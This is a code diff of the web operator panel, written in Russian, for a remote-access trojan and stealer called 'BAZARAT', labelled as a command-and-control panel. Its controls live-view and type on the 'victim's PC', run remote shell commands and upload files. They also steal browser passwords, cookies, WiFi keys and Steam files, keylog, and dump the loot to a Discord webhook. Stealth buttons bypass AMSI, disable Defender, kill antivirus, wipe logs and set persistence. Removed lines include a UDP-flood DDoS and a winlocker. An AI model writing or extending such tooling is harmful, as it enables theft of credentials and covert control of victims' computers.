-  to{opacity:1; transform:translateY(0) scale(1);}
-}
-.row{display:flex; gap:10px; flex-wrap:wrap; align-items:center;}
-
-#screenWrap{position:relative; flex:1; display:grid; place-items:center; background:#000; border-radius:16px; overflow:hidden; border:1px solid var(--stroke); min-height:300px; box-shadow:inset 0 0 50px rgba(0,0,0,0.8); transition:all 0.3s;}
-#screenWrap:hover{border-color:color-mix(in srgb,var(--accent) 40%, transparent);}
-#screen{max-width:100%; max-height:100%; object-fit:contain; cursor:crosshair; display:none; animation:fade 0.3s ease;}
-#screenEmpty{color:var(--muted); font-size:14px; animation:blink 2s ease infinite;}
-#hud{position:absolute; top:12px; left:12px; font-size:11px; font-family:'JetBrains Mono'; color:#9fb3d1; background:rgba(0,0,0,0.6); padding:5px 12px; border-radius:8px; border:1px solid var(--stroke); backdrop-filter:blur(4px); z-index:5;}
-
-#term{flex:1; overflow-y:auto; font:13px/1.6 'JetBrains Mono',monospace; background:rgba(0,0,0,0.5); border-radius:12px; padding:16px; border:1px solid var(--stroke); position:relative;}
-#term::before{content:''; position:absolute; top:0; left:0; right:0; height:2px; background:linear-gradient(90deg, var(--accent), var(--accent2)); border-radius:12px 12px 0 0;}
-.ln{white-space:pre-wrap; word-break:break-word; margin-bottom:2px; animation:fadeUp 0.15s ease;}
-.ln .t{color:#5b6b82; margin-right:8px;}
-.ln.info{color:#c7d2e5;}.ln.ok{color:#86efac;}.ln.err{color:#fca5a5;}
-.ln.warn{color:#fcd34d;}.ln.cmd{color:#93c5fd;}.ln.key{color:#c4b5fd;}
-.ln.clip{color:#67e8f9;}.ln.chat{color:#f9a8d4;}.ln.click{color:#fbbf24;}.ln.creds{color:#34d399;}
-
-.field{display:flex; flex-direction:column; gap:8px; padding:16px; border-radius:12px; background:rgba(0,0,0,0.15); border:1px solid var(--stroke); transition:all 0.3s ease;}
-.field:hover{border-color:color-mix(in srgb, var(--accent) 40%, transparent); box-shadow:0 0 15px color-mix(in srgb,var(--accent) 10%, transparent);}
-.field label{font-size:13px; color:var(--text); font-weight:500;}
-.themes{display:flex; gap:8px;}
-.themes button{flex:1;}
-input[type=range]{accent-color:var(--accent); width:100%; cursor:pointer;}
-
-/* Chat improvements */
-#chatLog{
-  flex:1; overflow-y:auto; display:flex; flex-direction:column; gap:10px; padding:16px;
-  background:rgba(0,0,0,0.15); border-radius:12px; border:1px solid var(--stroke);
-  position:relative; scroll-behavior:smooth;
-}
-#chatLog::before{
-  content:''; position:absolute; top:0; left:0; right:0; height:2px;
-  background:linear-gradient(90deg, var(--accent2), var(--accent), var(--accent2));
-  background-size:200% 100%;
-  animation:gradientShift 3s linear infinite;
-  border-radius:12px 12px 0 0;
-}
-#chatEmpty{
-  position:absolute; inset:0; display:grid; place-items:center; color:var(--muted);
-  font-size:13px; text-align:center; pointer-events:none; padding:20px;
-}
-.bub{
-  max-width:75%; padding:12px 16px; border-radius:16px; font-size:13.5px; line-height:1.45;
-  animation:bubblePop 0.3s cubic-bezier(0.175, 0.885, 0.32, 1.275);
-  position:relative; word-break:break-word;
-}
-@keyframes bubblePop{
-  from{opacity:0; transform:translateY(15px) scale(0.9);}
-  to{opacity:1; transform:translateY(0) scale(1);}
-}
-.bub.me{
-  align-self:flex-end; background:linear-gradient(135deg,var(--accent),var(--accent2));
-  color:#fff; border-bottom-right-radius:4px;
-  box-shadow:0 3px 12px color-mix(in srgb,var(--accent) 25%, transparent);
-}
-.bub.them{
-  align-self:flex-start; background:var(--panel-hover); border-bottom-left-radius:4px;
-  border:1px solid var(--stroke);
-}
-.bub a{color:#fff; text-decoration:underline;}
-.bub .time{display:block; font-size:10px; opacity:.7; margin-top:4px; font-family:'JetBrains Mono';}
-.bub .file-icon{font-size:20px; margin-right:6px;}
-
-#chatInputArea{
-  display:flex; gap:10px; align-items:center; padding:12px;
-  background:rgba(0,0,0,0.2); border-radius:16px; border:1px solid var(--stroke);
-  transition:all 0.3s ease;
-}
-#chatInputArea:focus-within{border-color:var(--accent); box-shadow:0 0 15px color-mix(in srgb,var(--accent) 20%, transparent);}
-#chatIn{background:transparent; border:none; padding:8px 12px; font-size:14px; flex:1;}
-#chatIn:focus{box-shadow:none; background:transparent;}
-#chatIn::placeholder{color:var(--muted);}
-
-#fsList{flex:1; overflow-y:auto; display:flex; flex-direction:column; gap:4px; background:rgba(0,0,0,0.15); border-radius:12px; padding:12px; border:1px solid var(--stroke); font:13px/1.5 'JetBrains Mono',monospace;}
-.fs-row{display:flex; align-items:center; gap:10px; padding:8px 10px; border-radius:8px; transition:all 0.2s ease; animation:slideIn 0.2s ease;}
-.fs-row:hover{background:var(--panel-hover); transform:translateX(3px);}
-.fs-row .nm{flex:1; overflow:hidden; text-overflow:ellipsis; white-space:nowrap; cursor:pointer; color:var(--text);}
-.fs-row .nm:hover{color:var(--accent); text-decoration:underline;}
-.fs-row .meta{color:var(--muted); font-size:11px; flex:0 0 auto; text-align:right;}
-.fs-row .ic{width:20px; text-align:center; flex:0 0 auto; font-size:16px;}
-.fs-row button{padding:4px 10px; font-size:11px; border-radius:6px;}
-.fs-empty{color:var(--muted); padding:20px; text-align:center; font-size:13px; animation:blink 3s ease infinite;}
-
-#clickGal{flex:1; overflow-y:auto; display:grid; grid-template-columns:repeat(auto-fill,minmax(220px,1fr)); gap:12px; align-content:start; padding-right:4px;}
-.shot{position:relative; border-radius:12px; overflow:hidden; border:1px solid var(--stroke); background:#000; cursor:zoom-in; animation:pop 0.35s cubic-bezier(0.175, 0.885, 0.32, 1.275); transition:all 0.3s ease;}
-.shot:hover{border-color:var(--accent); box-shadow:0 5px 20px color-mix(in srgb,var(--accent) 30%, transparent); transform:translateY(-3px) scale(1.02);}
-.shot img{width:100%; display:block; aspect-ratio:16/9; object-fit:cover; transition:transform 0.4s ease;}
-.shot:hover img{transform:scale(1.08);}
-.shot .cap{position:absolute; bottom:0; left:0; right:0; font-size:11px; font-family:'JetBrains Mono'; padding:6px 10px; background:linear-gradient(transparent, rgba(0,0,0,0.95)); color:#cbd5e1; white-space:nowrap; overflow:hidden; text-overflow:ellipsis;}
-#lightbox{position:fixed; inset:0; background:rgba(0,0,0,0.95); display:none; place-items:center; z-index:1000; padding:30px; cursor:zoom-out; backdrop-filter:blur(10px); animation:fade 0.2s ease;}
-#lightbox.on{display:grid;}
-#lightbox img{max-width:100%; max-height:100%; border-radius:12px; box-shadow:0 0 60px rgba(0,0,0,0.6); animation:pop 0.3s cubic-bezier(0.175, 0.885, 0.32, 1.275);}
-
-#chart{width:100%; height:200px; display:block; border-radius:12px; background:rgba(0,0,0,0.2); border:1px solid var(--stroke);}
-.legend{display:flex; gap:20px; font-size:12px; color:var(--muted); justify-content:center; margin-top:8px;}
-.legend i{display:inline-block; width:12px; height:12px; border-radius:3px; margin-right:6px; vertical-align:middle;}
-
-#toasts{position:fixed; bottom:24px; right:24px; display:flex; flex-direction:column; gap:10px; z-index:2000; max-width:350px;}
-.toast{
-  padding:14px 20px; border-radius:12px; font-size:13px; font-weight:500;
-  animation:toastIn 0.35s cubic-bezier(0.175, 0.885, 0.32, 1.275);
-  background:rgba(20,25,40,0.95); border:1px solid var(--stroke);
-  backdrop-filter:blur(10px); box-shadow:0 10px 25px rgba(0,0,0,0.4);
-  display:flex; align-items:center; gap:10px; transition:all 0.3s ease;
-}
-@keyframes toastIn{
-  from{opacity:0; transform:translateX(50px) scale(0.9);}
-  to{opacity:1; transform:translateX(0) scale(1);}
-}
-.toast.ok{border-color:var(--ok); border-left:4px solid var(--ok);}
-.toast.err{border-color:var(--err); border-left:4px solid var(--err);}
-.toast.info{border-color:var(--accent); border-left:4px solid var(--accent);}
-.toast.out{opacity:0; transform:translateX(50px); }
-.grid2{display:grid; grid-template-columns:repeat(auto-fill,minmax(180px,1fr)); gap:10px;}
-#musicBar{display:flex; gap:10px; align-items:center; margin-top:8px;}
-audio{width:100%; height:40px; border-radius:8px;}
-
-/* Loading spinner */
-.spinner{display:inline-block; width:16px; height:16px; border:2px solid rgba(255,255,255,0.2); border-top-color:var(--accent); border-radius:50%; animation:spin 0.8s linear infinite;}
-
-::-webkit-scrollbar{width:8px;height:8px;}
-::-webkit-scrollbar-thumb{background:rgba(255,255,255,0.15); border-radius:8px; transition:background 0.2s;}
-::-webkit-scrollbar-thumb:hover{background:color-mix(in srgb,var(--accent) 50%, transparent);}
-::-webkit-scrollbar-track{background:transparent;}
-
-@media(max-width:900px){
-  #app{grid-template-columns:1fr; grid-template-rows:auto 1fr; padding:10px; gap:10px;}
-  aside{max-height:280px; padding:10px;}
-  #devStatusCard{display:none !important;}
-  #sideTabs{flex-direction:row; flex-wrap:wrap; gap:4px; padding:8px 0;}
-  #sideTabs button{width:auto; padding:8px 10px;}
-  header{flex-direction:column; align-items:flex-start;}
+@media (max-width: 480px) {
+  #login .box { padding: 30px 20px; }
+  #login h1 { font-size: 28px; }
+  .bub { max-width: 90%; font-size: 13px; }
+  #chatInputArea { padding: 6px; }
+  #chatIn { padding: 8px; font-size: 13px; }
 }
 </style>
 </head>
@@ -320,10 +307,10 @@ audio{width:100%; height:40px; border-radius:8px;}
 <div id="login">
   <div class="box glass">
     <h1>BAZARAT</h1>
-    <p>Command &amp; Control</p>
-    <input id="pwd" type="password" placeholder="Пароль панели" autocomplete="current-password" style="text-align:center; letter-spacing:2px; font-size:18px;">
-    <button class="primary" style="width:100%; margin-top:20px; padding:14px; font-size:16px;" onclick="doLogin()">Войти</button>
-    <p id="loginErr" style="color:var(--err); margin-top:15px; height:16px; font-weight:600;"></p>
+    <p>Command & Control Panel</p>
+    <input id="pwd" type="password" placeholder="Введите пароль" autocomplete="current-password" style="text-align:center; letter-spacing:2px; font-size:16px; margin-bottom: 10px;">
+    <button class="primary" style="width:100%; padding:14px; font-size:15px; font-weight:600;" onclick="doLogin()">Войти в систему</button>
+    <p id="loginErr" style="color:var(--err); margin-top:15px; height:16px; font-size:13px; font-weight:600;"></p>
   </div>
 </div>
 
@@ -332,14 +319,13 @@ audio{width:100%; height:40px; border-radius:8px;}
     <span class="statusDot" id="dscDot"></span>
     <span class="name" id="dscName">—</span>
   </div>
-  <div class="statusText" id="dscStatus">OFFLINE</div>
   <div class="info">
-    <div class="row-item"><span>Пользователь:</span><span id="dscUser">—</span></div>
-    <div class="row-item"><span>ОС:</span><span id="dscOS">—</span></div>
+    <div class="row-item"><span>USER:</span><span id="dscUser">—</span></div>
+    <div class="row-item"><span>OS:</span><span id="dscOS">—</span></div>
     <div class="row-item"><span>IP:</span><span id="dscIP">—</span></div>
   </div>
   <div class="ping">
-    <span style="font-size:11px; color:var(--muted);">Связь:</span>
+    <span style="font-size:11px; color:var(--muted);">PING</span>
     <div class="bar"><div class="fill" id="dscPing"></div></div>
     <span class="val" id="dscPingVal">—</span>
   </div>
@@ -353,11 +339,10 @@ audio{width:100%; height:40px; border-radius:8px;}
       <button style="font-size:12px; padding:10px;" onclick="logout()" title="Выйти">⎋</button>
     </div>
     <div id="devices"></div>
-    <div style="padding:10px 4px; font-size:12px; color:var(--muted); text-align:center;" id="counts">—</div>
+    <div style="padding:10px 4px; font-size:11px; color:var(--muted); text-align:center;" id="counts">—</div>
 
-    <!-- Categories in sidebar -->
     <div id="sideTabs">
-      <div class="label">Категории</div>
+      <div class="label">Управление</div>
       <button data-pane="remote" class="act"><span class="icon">🖥️</span> Экран</button>
       <button data-pane="term"><span class="icon">💻</span> Терминал</button>
       <button data-pane="files"><span class="icon">📁</span> Файлы</button>
@@ -365,7 +350,7 @@ audio{width:100%; height:40px; border-radius:8px;}
       <button data-pane="steal"><span class="icon">🔐</span> Стиллер</button>
       <button data-pane="sys"><span class="icon">⚙️</span> Система</button>
       <button data-pane="chat"><span class="icon">💬</span> Чат</button>
-      <button data-pane="stats"><span class="icon">📊</span> Статистика</button>
+      <button data-pane="stats"><span class="icon">📊</span> Статы</button>
       <button data-pane="set"><span class="icon">🎨</span> Настройки</button>
     </div>
   </aside>
@@ -373,8 +358,8 @@ audio{width:100%; height:40px; border-radius:8px;}
   <main>
     <header class="glass">
       <div style="display:flex; flex-direction:column; gap:4px; min-width:0;">
-        <b id="curName" style="font-size:16px; overflow:hidden; text-overflow:ellipsis; white-space:nowrap; color:var(--accent);">Устройство не выбрано</b>
-        <small id="curMeta" style="color:var(--muted); font-size:12px; font-family:'JetBrains Mono';">—</small>
+        <b id="curName" style="font-size:16px; overflow:hidden; text-overflow:ellipsis; white-space:nowrap; color:var(--accent); font-family:'Outfit',sans-serif;">Устройство не выбрано</b>
+        <small id="curMeta" style="color:var(--muted); font-size:11px; font-family:'JetBrains Mono';">—</small>
       </div>
       <div style="font-size:13px; color:var(--muted); display:flex; align-items:center; gap:8px;">
         <span id="activeTabLabel" style="font-weight:600; color:var(--text);">🖥️ Экран</span>
@@ -386,17 +371,16 @@ audio{width:100%; height:40px; border-radius:8px;}
       <div class="pane act" data-pane="remote">
         <div class="row">
           <button class="primary" id="btnStream" onclick="toggleStream()">▶ Начать поток</button>
-          <span style="font-size:12px; color:var(--muted); font-family:'JetBrains Mono'; background:rgba(0,0,0,0.2); padding:4px 10px; border-radius:6px;" id="fps">0 fps</span>
+          <span style="font-size:12px; color:var(--muted); font-family:'JetBrains Mono'; background:rgba(0,0,0,0.3); padding:6px 12px; border-radius:8px; border:1px solid var(--stroke);" id="fps">0 fps</span>
         </div>
         <div id="screenWrap">
-          <span id="screenEmpty">Поток не запущен</span>
+          <span id="screenEmpty">Поток не запущен<br><small style="font-size:12px; opacity:0.6;">Нажмите "Начать поток"</small></span>
           <img id="screen" alt="screen">
           <div id="hud">клик / колесо / ввод работают напрямую</div>
         </div>
-        <div class="row" style="background:rgba(0,0,0,0.15); padding:10px; border-radius:12px; border:1px solid var(--stroke);">
-          <input id="typeBox" placeholder="Текст для ввода на ПК жертвы…" style="flex:1; background:transparent; border:none; padding:8px;"
-                 onkeydown="if(event.key==='Enter'){sendText();}">
-          <button onclick="sendText()">Отправить</button>
+        <div class="row" style="background:rgba(0,0,0,0.2); padding:12px; border-radius:14px; border:1px solid var(--stroke);">
+          <input id="typeBox" placeholder="Текст для ввода на ПК жертвы…" style="flex:1; background:transparent; border:none; padding:8px;" onkeydown="if(event.key==='Enter'){sendText();}">
+          <button onclick="sendText()">Ввод</button>
           <div style="width:1px; height:24px; background:var(--stroke); margin:0 5px;"></div>
           <button onclick="cmd('key:press',{key:'enter'})" title="Enter">⏎</button>
           <button onclick="cmd('key:press',{key:'esc'})" title="Esc">Esc</button>
@@ -408,16 +392,14 @@ audio{width:100%; height:40px; border-radius:8px;}
       <div class="pane" data-pane="term">
         <div class="row">
           <button onclick="cmd('term:cmd',{line:'whoami && hostname'})">ℹ️ Инфо</button>
-          <button onclick="cmd('term:cmd',{line:'ipconfig /all'})">🌐 ipconfig</button>
+          <button onclick="cmd('term:cmd',{line:'ipconfig /all'})">🌐 IP</button>
           <button onclick="cmd('term:cmd',{line:'tasklist'})">📋 Процессы</button>
           <button onclick="cmd('term:cmd',{line:'net user'})">👥 Юзеры</button>
-          <button onclick="cmd('term:cmd',{line:'netstat -an'})">📡 netstat</button>
-          <button onclick="clearTerm()" style="margin-left:auto; border-color:var(--err); color:#ffd9d9;">🗑️ Очистить</button>
+          <button onclick="clearTerm()" style="margin-left:auto; border-color:var(--err); color:#fca5a5;">🗑️ Очистить</button>
         </div>
         <div id="term"></div>
         <div class="row">
-          <input id="termIn" placeholder="C:\> команда..." style="flex:1; font-family:'JetBrains Mono';" autocomplete="off"
-                 onkeydown="if(event.key==='Enter'){runTerm();}">
+          <input id="termIn" placeholder="C:\> команда..." style="flex:1; font-family:'JetBrains Mono';" autocomplete="off" onkeydown="if(event.key==='Enter'){runTerm();}">
           <button class="primary" onclick="runTerm()">Выполнить</button>
         </div>
       </div>
@@ -425,17 +407,15 @@ audio{width:100%; height:40px; border-radius:8px;}
       <!-- FILES -->
       <div class="pane" data-pane="files">
         <div class="row">
-          <button onclick="fsUp()" title="Вверх" style="padding:10px 15px;">↑</button>
-          <input id="fsPath" placeholder="C:\\ или пусто = список дисков" style="flex:1; font-family:'JetBrains Mono';"
-                 onkeydown="if(event.key==='Enter')fsList(val('fsPath'))">
+          <button onclick="fsUp()" title="Вверх" style="padding:10px 14px;">↑</button>
+          <input id="fsPath" placeholder="C:\ или пусто = список дисков" style="flex:1; font-family:'JetBrains Mono';" onkeydown="if(event.key==='Enter')fsList(val('fsPath'))">
           <button class="primary" onclick="fsList(val('fsPath'))">Перейти</button>
           <button onclick="fsList('')">Диски</button>
-          <button onclick="fsList(fsCwd)" title="Обновить">⟳</button>
         </div>
-        <div class="row" style="background:rgba(0,0,0,0.1); padding:10px; border-radius:12px; border:1px dashed var(--stroke);">
-          <span style="font-size:12px; color:var(--muted);">Загрузить файл с сервера:</span>
-          <input type="file" id="fsFile" style="flex:1; padding:5px;">
-          <button onclick="fsUpload()">⬆ Залить на ПК</button>
+        <div class="row" style="background:rgba(0,0,0,0.15); padding:12px; border-radius:12px; border:1px dashed var(--stroke);">
+          <span style="font-size:12px; color:var(--muted);">Загрузить на ПК:</span>
+          <input type="file" id="fsFile" style="flex:1; padding:6px; font-size:12px;">
+          <button onclick="fsUpload()">⬆ Залить</button>
         </div>
         <div id="fsList"><div class="fs-empty">Выбери устройство и укажи путь</div></div>
       </div>
@@ -446,14 +426,13 @@ audio{width:100%; height:40px; border-radius:8px;}
           <button class="primary" onclick="cmd('click:start')">▶ Включить слежку</button>
           <button onclick="cmd('click:stop')" style="border-color:var(--warn); color:var(--warn);">⏸ Выключить</button>
           <button onclick="document.getElementById('clickGal').innerHTML=''" style="margin-left:auto;">Очистить</button>
-          <span style="font-size:11px; color:var(--muted);">пачки раз в 10 с, JPEG q40</span>
         </div>
         <div id="clickGal"></div>
       </div>
 
       <!-- STEALER -->
       <div class="pane" data-pane="steal">
-        <h3>Браузеры</h3>
+        <h3 style="font-size:16px; margin-bottom:10px;">Браузеры и данные</h3>
         <div class="grid2">
           <button onclick="cmd('steal:browsers')">🔑 Пароли / куки</button>
           <button onclick="cmd('steal:wifi')">📶 WiFi-пароли</button>
@@ -462,55 +441,31 @@ audio{width:100%; height:40px; border-radius:8px;}
           <button onclick="cmd('steal:steam')">🕹️ Steam ssfn</button>
           <button onclick="cmd('steal:files')">📁 Скан диска</button>
         </div>
-        <h3>Всё сразу</h3>
+        <h3 style="font-size:16px; margin:16px 0 10px;">Массовый сбор</h3>
         <div class="row">
           <button class="primary" onclick="cmd('steal:all')">Полный сбор</button>
-          <button onclick="cmd('steal:sysinfo')">ℹ️ Системная инфа</button>
           <button class="primary" onclick="dumpAll()" style="margin-left:auto; background:linear-gradient(135deg,var(--warn),#d97706);">📦 Выгрузить в Discord</button>
         </div>
-        <h3>Перехват</h3>
+        <h3 style="font-size:16px; margin:16px 0 10px;">Перехват</h3>
         <div class="row">
           <button onclick="cmd('keylog:start')">⌨️ Кейлоггер ВКЛ</button>
           <button onclick="cmd('keylog:stop')">⌨️ Кейлоггер ВЫКЛ</button>
-          <button onclick="cmd('clip:start')">📋 Клипборд ВКЛ</button>
-          <button onclick="cmd('clip:stop')">📋 Клипборд ВЫКЛ</button>
           <button onclick="cmd('keylog:dump')">Слить буфер</button>
         </div>
       </div>
 
       <!-- SYSTEM -->
       <div class="pane" data-pane="sys">
-        <h3>Stealth (Скрытность)</h3>
+        <h3 style="font-size:16px; margin-bottom:10px;">Stealth (Скрытность)</h3>
         <div class="grid2">
           <button onclick="cmd('stealth:amsi')">🛡️ Bypass AMSI</button>
           <button onclick="cmd('stealth:defender')">🛑 Отключить Defender</button>
-          <button onclick="cmd('stealth:killav')">🔪 Убить антивирусы</button>
+          <button onclick="cmd('stealth:killav')">🔪 Убить AV</button>
           <button onclick="cmd('stealth:logs')">🧹 Очистить логи</button>
           <button onclick="cmd('stealth:persist')">🔗 Автозагрузка</button>
-          <button onclick="cmd('stealth:vm')">👻 Проверка на VM</button>
-          <button onclick="cmd('stealth:hollow')">🕳️ Process Hollowing</button>
           <button onclick="cmd('stealth:status')">📊 Статус защиты</button>
-          <button onclick="cmd('stealth:all')" style="grid-column:1/-1; border-color:var(--ok); color:var(--ok);">Всё сразу</button>
         </div>
-        <h3>Приколы</h3>
-        <div class="grid2">
-          <button onclick="cmd('sys:bsod')">💀 Фейковый BSOD</button>
-          <button onclick="cmd('sys:winlock',{sec:60})">🔒 Винлокер 60с</button>
-          <button onclick="cmd('sys:unlock')">🔓 Разблокировать</button>
-          <button onclick="cmd('sys:cmdbomb',{count:20})">💣 CMD-бомба</button>
-          <button onclick="cmd('sys:invmouse')">🖱️ Инверсия мыши</button>
-          <button onclick="cmd('sys:cdrom')">💿 Открыть CD-ROM</button>
-          <button onclick="cmd('sys:wallpaper')">🖼️ Сменить обои</button>
-          <button onclick="cmd('sys:beep')">🔊 Пищалка</button>
-        </div>
-        <h3>DDoS</h3>
-        <div class="row" style="background:rgba(239,68,68,0.05); padding:12px; border-radius:12px; border:1px solid rgba(239,68,68,0.2);">
-          <input id="ddosHost" placeholder="8.8.8.8" style="max-width:180px; font-family:'JetBrains Mono';">
-          <input id="ddosPort" placeholder="53" value="53" style="max-width:90px; font-family:'JetBrains Mono';">
-          <input id="ddosSec" placeholder="30" value="30" style="max-width:90px; font-family:'JetBrains Mono';">
-          <button class="danger" onclick="cmd('sys:ddos',{host:val('ddosHost'),port:+val('ddosPort')||53,sec:+val('ddosSec')||30})">UDP Flood</button>
-        </div>
-        <h3>Питание / удаление</h3>
+        <h3 style="font-size:16px; margin:16px 0 10px;">Управление</h3>
         <div class="row" style="margin-top:10px;">
           <button onclick="cmd('sys:shutdown')">💀 Выключить</button>
           <button onclick="cmd('sys:reboot')">🔄 Перезагрузить</button>
@@ -523,14 +478,13 @@ audio{width:100%; height:40px; border-radius:8px;}
         <div id="chatLog">
           <div id="chatEmpty">
             💬 Нет сообщений<br>
-            <small style="font-size:11px; opacity:.7;">Напиши сообщение — оно появится на экране жертвы</small>
+            <small style="font-size:11px; opacity:.7; margin-top:5px;">Напиши сообщение — оно появится на экране жертвы</small>
           </div>
         </div>
         <div id="chatInputArea">
-          <input id="chatIn" placeholder="Сообщение на экран жертвы…" autocomplete="off"
-                 onkeydown="if(event.key==='Enter'&&!event.shiftKey){event.preventDefault();sendChat();}">
+          <input id="chatIn" placeholder="Сообщение на экран жертвы…" autocomplete="off" onkeydown="if(event.key==='Enter'&&!event.shiftKey){event.preventDefault();sendChat();}">
           <input type="file" id="chatFile" style="display:none" onchange="sendChatFile(event)">
-          <button onclick="document.getElementById('chatFile').click()" style="padding:10px; border-radius:50%; width:42px; height:42px; min-width:42px;" title="Прикрепить файл">📎</button>
+          <button onclick="document.getElementById('chatFile').click()" style="padding:10px; border-radius:12px; width:42px; height:42px; min-width:42px;" title="Прикрепить файл">📎</button>
           <button class="primary" onclick="sendChat()" style="border-radius:12px; padding:10px 20px;">Отправить</button>
         </div>
       </div>
@@ -538,49 +492,32 @@ audio{width:100%; height:40px; border-radius:8px;}
       <!-- STATS -->
       <div class="pane" data-pane="stats">
         <div class="row" style="justify-content:space-between; margin-bottom:10px;">
-          <h3 style="margin:0;">Онлайн за 24 часа</h3>
+          <h3 style="margin:0; font-size:16px;">Онлайн за 24 часа</h3>
           <button onclick="loadStats()">⟳ Обновить</button>
         </div>
-        <canvas id="chart" width="1400" height="340"></canvas>
-        <div class="legend">
-          <span><i style="background:var(--ok)"></i>онлайн (среднее за час)</span>
-          <span><i style="background:var(--muted)"></i>всего устройств</span>
-        </div>
-        <div id="statsSummary" style="font-size:13px; color:var(--muted); text-align:center; margin-top:15px; font-family:'JetBrains Mono';"></div>
+        <canvas id="chart" width="1400" height="340" style="width:100%; height:auto; border-radius:12px; background:rgba(0,0,0,0.2); border:1px solid var(--stroke);"></canvas>
+        <div id="statsSummary" style="font-size:12px; color:var(--muted); text-align:center; margin-top:15px; font-family:'JetBrains Mono';"></div>
       </div>
 
       <!-- SETTINGS -->
       <div class="pane" data-pane="set">
         <div class="field">
-          <label>Задержка кадров: <b id="intVal" style="color:var(--accent);">80</b> мс</label>
-          <input type="range" id="interval" min="13" max="300" value="80"
-                 oninput="document.getElementById('intVal').textContent=this.value; applyInterval()">
+          <label style="font-size:13px; font-weight:500;">Задержка кадров: <b id="intVal" style="color:var(--accent);">80</b> мс</label>
+          <input type="range" id="interval" min="13" max="300" value="80" oninput="document.getElementById('intVal').textContent=this.value; applyInterval()">
         </div>
         <div class="field">
-          <label>Тема оформления</label>
+          <label style="font-size:13px; font-weight:500;">Тема оформления</label>
           <div class="themes">
-            <button onclick="setTheme('classic')" id="th-classic">Classic (Dark)</button>
-            <button onclick="setTheme('amoled')" id="th-amoled">AMOLED (Black)</button>
-            <button onclick="setTheme('neon')" id="th-neon">Neon (Cyber)</button>
+            <button onclick="setTheme('classic')" id="th-classic">Classic</button>
+            <button onclick="setTheme('amoled')" id="th-amoled">AMOLED</button>
+            <button onclick="setTheme('neon')" id="th-neon">Neon</button>
           </div>
         </div>
         <div class="field">
-          <label>Музыка (локальный MP3)</label>
-          <input type="file" id="mp3" accept="audio/*" onchange="loadTrack(event)" style="padding:8px; background:transparent; border:none; padding-left:0;">
-          <div id="musicBar"><audio id="player" controls></audio></div>
-        </div>
-        <div class="field">
-          <label>Discord Webhook</label>
+          <label style="font-size:13px; font-weight:500;">Discord Webhook</label>
           <div class="row">
             <button onclick="webhookTest()">Тест вебхука</button>
             <button onclick="dumpAll()">📦 Дамп агента</button>
-          </div>
-        </div>
-        <div class="field">
-          <label>Массовая рассылка команды (Broadcast)</label>
-          <div class="row">
-            <input id="bcAction" placeholder="sys:bsod" style="flex:1; font-family:'JetBrains Mono';">
-            <button onclick="sock.emit('broadcast',{action:val('bcAction'),args:{}})">Разослать всем</button>
           </div>
         </div>
       </div>
@@ -596,7 +533,7 @@ audio{width:100%; height:40px; border-radius:8px;}
 let sock = null, token = localStorage.getItem("br_token") || "";
 let agents = [], current = null, streaming = false, frames = 0;
 let fsCwd = "", fsParent = null, statsTimer = null;
-let chatHistories = {}; // per-device chat history
+let chatHistories = {};
 let pingTimer = null, lastPingSent = 0, lastPongRecv = 0;
 const $ = s => document.querySelector(s);
 const val = id => (document.getElementById(id).value || "").trim();
@@ -614,8 +551,8 @@ const val = id => (document.getElementById(id).value || "").trim();
     constructor(){ this.reset(); }
     reset(){
       this.x = Math.random()*W; this.y = Math.random()*H;
-      this.vx = (Math.random()-0.5)*0.5; this.vy = (Math.random()-0.5)*0.5;
-      this.r = Math.random()*2+0.5; this.o = Math.random()*0.4+0.1;
+      this.vx = (Math.random()-0.5)*0.4; this.vy = (Math.random()-0.5)*0.4;
+      this.r = Math.random()*2+0.5; this.o = Math.random()*0.3+0.1;
     }
     step(){
       this.x += this.vx; this.y += this.vy;
@@ -629,22 +566,21 @@ const val = id => (document.getElementById(id).value || "").trim();
       ctx.fill();
     }
   }
-  for(let i=0;i<50;i++) particles.push(new P());
+  for(let i=0;i<40;i++) particles.push(new P());
 
   function loop(){
     ctx.clearRect(0,0,W,H);
     for(const p of particles){ p.step(); p.draw(); }
-    // connections
     for(let i=0;i<particles.length;i++){
       for(let j=i+1;j<particles.length;j++){
         const dx = particles[i].x - particles[j].x;
         const dy = particles[i].y - particles[j].y;
         const d = Math.sqrt(dx*dx + dy*dy);
-        if(d < 100){
+        if(d < 120){
           ctx.beginPath();
           ctx.moveTo(particles[i].x, particles[i].y);
           ctx.lineTo(particles[j].x, particles[j].y);
-          ctx.strokeStyle = `rgba(120,160,255,${0.08*(1-d/100)})`;
+          ctx.strokeStyle = `rgba(120,160,255,${0.06*(1-d/120)})`;
           ctx.lineWidth = 0.5;
           ctx.stroke();
         }
@@ -696,22 +632,19 @@ function boot(){
   sock.on("toast", d => toast(d.text, d.level));
   sock.on("log", d => { if(current && d.hwid === current) addLog(d.text, d.level, d.ts); });
   sock.on("keylog", d => { if(current && d.hwid === current) addLog("⌨ " + d.keys, "key"); });
-  sock.on("clipboard", d => { if(current && d.hwid === current) addLog("📋 " + d.text, "clip"); });
   sock.on("chat", d => {
     if(current && d.hwid === current){
       pushChat(d.text, "them", d.url);
-      // play notification sound
       playNotif();
     }
   });
   sock.on("screen", d => drawFrame(d.img));
   sock.on("fs", d => { if(current && d.hwid === current) fsHandle(d); });
   sock.on("click_batch", d => { if(current && d.hwid === current) addShots(d.shots || []); });
-  sock.on("command_sent", d => addLog(`→ ${d.action}`, "cmd"));
   sock.on("pong", () => { lastPongRecv = Date.now(); });
 
   loadAgents();
-  setInterval(loadAgents, 12000);
+  setInterval(loadAgents, 15000);
   loadStats();
   statsTimer = setInterval(loadStats, 60000);
 }
@@ -766,6 +699,7 @@ function renderAgents(){
   box.innerHTML = "";
   if(!agents.length){
     box.innerHTML = '<div style="padding:20px;color:var(--muted);font-size:13px;text-align:center;">Нет устройств</div>';
+    return;
   }
   for(const a of agents){
     const d = document.createElement("div");
@@ -796,8 +730,8 @@ function updateDevStatusCard(){
   const dot = $("#dscDot");
   dot.className = "statusDot " + (a.online ? "online" : "offline");
   $("#dscName").textContent = a.hostname || "?";
-  $("#dscStatus").textContent = a.online ? "🟢 ONLINE" : "🔴 OFFLINE";
-  $("#dscStatus").className = "statusText " + (a.online ? "online" : "offline");
+  $("#dscStatus").textContent = a.online ? "ONLINE" : "OFFLINE";
+  $("#dscStatus").style.color = a.online ? "var(--ok)" : "var(--err)";
   $("#dscUser").textContent = a.username || "—";
   $("#dscOS").textContent = (a.os || "—").slice(0, 18);
   $("#dscIP").textContent = a.ip || "—";
@@ -811,12 +745,11 @@ function select(hwid){
   $("#curMeta").textContent = a ? `${a.username} · ${a.os} · ${a.ip}` : "—";
   $("#btnStream").textContent = "▶ Начать поток";
